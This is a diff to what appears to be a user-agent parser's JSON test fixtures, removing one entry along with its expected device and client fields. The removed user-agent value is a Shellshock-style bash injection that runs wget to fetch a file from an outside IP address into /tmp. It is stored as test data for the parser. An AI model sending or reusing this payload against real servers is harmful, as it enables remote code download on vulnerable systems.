@@ -46,51 +46,6 @@
   },
   {
     "headers": {
-      "user-agent": "() { :;}; /usr/bin/wget -O /tmp/cbs http://74.201.85.68/.../wow"
-    },
-    "device": {
-      "architecture": "",
-      "deviceName": null,
-      "marketingName": null,
-      "manufacturer": "unknown",
-      "brand": "unknown",
-      "display": {
-        "width": null,
-        "height": null,
-        "touch": false,
-        "size": null
-      },
-      "type": "unknown",
-      "ismobile": false,
-      "istv": false,
-      "dualOrientation": null,
-      "simCount": 0,
-      "bits": 0
-    },
-    "client": {
-      "name": "wget",
-      "modus": null,
-      "version": null,
-      "manufacturer": "free-software-foundation",
-      "type": "library",
-      "isbot": false,
-      "bits": 0
-    },
-    "os": {
-      "name": null,
-      "marketingName": null,
-      "version": null,
-      "manufacturer": "unknown",
-      "bits": 0
-    },
-    "engine": {
-      "name": null,
-      "version": null,
-      "manufacturer": "unknown"
-    }
-  },
-  {
-    "headers": {
       "user-agent": "Wget/1.11.4"
     },
     "device": {
